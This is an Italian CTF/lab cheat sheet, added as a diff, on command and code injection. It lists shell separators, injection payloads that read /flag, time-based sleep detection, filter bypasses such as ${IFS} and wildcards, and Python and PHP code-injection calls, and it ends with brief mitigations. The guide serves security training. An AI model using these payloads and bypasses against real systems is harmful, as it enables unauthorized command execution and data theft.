@@ -1,0 +1,124 @@
+================================================================================
+COMMAND INJECTION / CODE INJECTION — GUIDA APPROFONDITA (CTF / LAB)
+Riferimento: WS_1.3 - Command and Code injections
+================================================================================
+Solo target autorizzati.
+================================================================================
+
+--------------------------------------------------------------------------------
+1) COMMAND INJECTION — SEPARATORI (LINUX / UNIX)
+--------------------------------------------------------------------------------
+
+Se l'input viene incollato dentro una stringa passata a /bin/sh -c "...":
+
+  ; comando        # esegue dopo il comando originale
+  | comando        # pipe: stdout del primo al secondo
+  || comando       # se il primo fallisce, esegue il secondo
+  && comando       # se il primo ha successo, esegue il secondo
+  `comando`        # substitution
+  $(comando)       # substitution (preferibile, annidabile)
+  newline (\\n)    # alcuni codici splittano comandi su newline
+
+Esempi didattici (parametro "host" passato a ping):
+
+  127.0.0.1; id
+  127.0.0.1 | cat /flag
+  127.0.0.1`cat /flag`
+  127.0.0.1$(cat /flag)
+
+Windows (cmd.exe):
+
+  dir & whoami
+  dir && whoami
+  dir | type C:\\flag.txt
+
+
+--------------------------------------------------------------------------------
+2) RILEVAZIONE TIME-BASED (SENZA LEGGERE OUTPUT)
+--------------------------------------------------------------------------------
+
+Linux:
+
+  ; sleep 5
+  | sleep 5
+  `sleep 5`
+  $(sleep 5)
+
+Windows:
+
+  & ping -n 5 127.0.0.1 > NUL
+
+Misura il tempo di risposta HTTP: se con payload si allunga in modo stabile,
+probabilmente c'è esecuzione comandi.
+
+
+--------------------------------------------------------------------------------
+3) BYPASS FILTRI COMUNI NELLE CHALLENGE
+--------------------------------------------------------------------------------
+
+--- 3.1 Caratteri ; | & filtrati ---
+
+  - Prova backtick o $() se non filtrati.
+  - Prova newline (encoding %0a in query string, o JSON raw newline).
+  - Prova tab %09 al posto dello spazio se il filtro è su " ; " letterale.
+
+--- 3.2 Parola "cat" o "flag" bloccata ---
+
+  - Alternativi: head, tail, sort, less (se TTY), base64:
+      /flag → base64 /flag   (output testuale, a volte più facile da vedere in risposta)
+  - Wildcard (shell globbing):
+      /???/??ag   (esempio concettuale — dipende da path e permessi)
+  - Spazi alternativi: ${IFS}, $IFS$9
+
+--- 3.3 Slash / bloccato ---
+
+  Raro in shell pura; più comune in path traversal. Se è command inj su Windows,
+  usa \\.
+
+--- 3.4 Blacklist di comandi (ping, curl, wget) ---
+
+  - Usa binari meno "sospetti" presenti nel container CTF: od, dd, awk, python3 -c
+  - Esempio (se python3 c'è):
+
+      python3 -c 'print(open("/flag").read())'
+
+
+--------------------------------------------------------------------------------
+4) CODE INJECTION (LINGUAGGIO)
+--------------------------------------------------------------------------------
+
+Segnali:
+  - eval(), exec(), compile() su input
+  - template engines server-side (Jinja2, Twig, Thymeleaf) → spesso catena verso RCE
+
+Esempio astratto Python (CTF):
+
+  __import__('os').system('id')
+
+PHP:
+
+  system('id');
+  passthru('id');
+
+
+--------------------------------------------------------------------------------
+5) WORKFLOW IN GARA
+--------------------------------------------------------------------------------
+
+  1) Trova funzionalità "di sistema" (ping, traceroute, resize, generatore PDF).
+  2) Prova separatori leggeri: ; | newline.
+  3) Se filtri: passa a substitution, sleep, encoding, IFS.
+  4) Quando hai RCE: cerca flag in env, /flag, /home/*/flag.txt.
+
+
+--------------------------------------------------------------------------------
+6) MITIGAZIONE
+--------------------------------------------------------------------------------
+
+  Non invocare shell con stringa concatenata; usare argv[]; allowlist di argomenti;
+  disabilitare funzioni pericolose; sandbox.
+
+
+================================================================================
+FINE GUIDA
+================================================================================
